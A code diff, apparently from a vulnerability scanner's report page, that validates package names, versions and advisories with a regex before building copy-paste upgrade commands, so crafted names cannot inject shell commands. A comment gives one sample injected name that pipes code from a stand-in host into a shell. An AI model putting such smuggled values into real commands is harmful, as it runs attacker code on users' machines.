@@ -864,22 +864,28 @@
     return td;
   }
 
+  // A name, version or advisory a fix command may hold. Package names come
+  // from the scanned images' package databases, and a command a reader
+  // copies must not run what a crafted name, such as "x;curl evil|sh", adds.
+  const SHELL_WORD = /^[A-Za-z0-9@][A-Za-z0-9._+:@\/~-]*$/;
+
   // fixCommand gives the command that installs the fixed version, where one
-  // command does it.
+  // command does it and every name and version in it is a plain word.
   function fixCommand(r) {
-    const p = r.package, v = r.fix_to, all = [p, ...(r.packages || [])].join(" ");
+    const p = r.package, v = r.fix_to, names = [p, ...(r.packages || [])], all = names.join(" ");
+    const plain = (text, ...words) => (words.every((w) => SHELL_WORD.test(w)) ? text : "");
     switch (r.ecosystem) {
-      case "go": return "go get " + p + "@" + (v.startsWith("v") ? v : "v" + v);
-      case "npm": return "npm install " + p + "@" + v;
-      case "python": return "pip install '" + p + ">=" + v + "'";
-      case "rust": return "cargo update -p " + p + " --precise " + v;
-      case "ruby": return "bundle update " + p;
-      case "php": return "composer require " + p + ":^" + v;
+      case "go": return plain("go get " + p + "@" + (v.startsWith("v") ? v : "v" + v), p, v);
+      case "npm": return plain("npm install " + p + "@" + v, p, v);
+      case "python": return plain("pip install '" + p + ">=" + v + "'", p, v);
+      case "rust": return plain("cargo update -p " + p + " --precise " + v, p, v);
+      case "ruby": return plain("bundle update " + p, p);
+      case "php": return plain("composer require " + p + ":^" + v, p, v);
       // Distribution commands run unattended in a Containerfile: -y, and the
       // package lists a container image ships without. dnf fetches its own.
-      case "rpm": return /^FEDORA-/.test(r.advisory || "") ? "dnf upgrade -y --advisory=" + r.advisory : "dnf upgrade -y " + all;
-      case "deb": return "apt-get update && apt-get install -y --only-upgrade " + all;
-      case "apk": return "apk upgrade --no-cache " + all;
+      case "rpm": return /^FEDORA-/.test(r.advisory || "") ? plain("dnf upgrade -y --advisory=" + r.advisory, r.advisory) : plain("dnf upgrade -y " + all, ...names);
+      case "deb": return plain("apt-get update && apt-get install -y --only-upgrade " + all, ...names);
+      case "apk": return plain("apk upgrade --no-cache " + all, ...names);
     }
     return "";
   }
@@ -924,7 +930,7 @@
       out.push(el("p", null, el("b", { text: wont ? "The vendor will not fix it. " : "No fixed version exists yet. " }),
         urgent(r) ? "Until one does: mitigate it (keep untrusted input away from the vulnerable code, or turn the feature off), replace " + r.package + ", or accept the risk with a reason."
           : "Watch for a fix, or accept the risk with a reason."));
-      if (r.ecosystem === "go" && urgent(r)) out.push(el("p", { class: "muted", text: "A patched fork can replace the module in go.mod:" }), command("go mod edit -replace=" + r.package + "=<fork>@<version>"));
+      if (r.ecosystem === "go" && urgent(r) && SHELL_WORD.test(r.package)) out.push(el("p", { class: "muted", text: "A patched fork can replace the module in go.mod:" }), command("go mod edit -replace=" + r.package + "=<fork>@<version>"));
     }
     if (r.due) out.push(el("p", null, "Deadline " + r.due + " (" + dueText(r) + ")."));
     return out;
